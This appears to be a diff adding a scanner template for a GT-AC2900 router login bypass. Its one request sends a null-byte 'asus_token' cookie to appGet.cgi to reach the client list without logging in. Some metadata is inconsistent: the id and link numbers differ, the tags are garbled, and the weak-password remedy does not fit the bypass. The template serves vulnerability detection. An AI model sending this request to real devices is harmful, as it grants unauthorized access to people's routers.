@@ -1,0 +1,70 @@
+Id:
+VulnIde: 'vuln-Tss-9990'
+Name: 'GT-AC2900 登录绕过'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/appGet.cgi?hook=get_cfg_clientlist()'
+    Headers: |-
+      Cookie: asus_token=\0Invalid; clickedItem_tab=0
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      get_cfg_clientlist
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】GT-AC2900 登录绕过
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-22200），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：A,C,2,9,0,0,,,A
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-22200）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=122200
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: GT-AC2900 登录绕过
+    Description: |
+      【语料描述】GT-AC2900 登录绕过
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-22200），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：A,C,2,9,0,0,,,A
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-22200）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-22200)
+    Description: |
+      [Corpus] GT-AC2900 登录绕过 (xsssql aid-22200). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: A,C,2,9,0,0,,,A.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
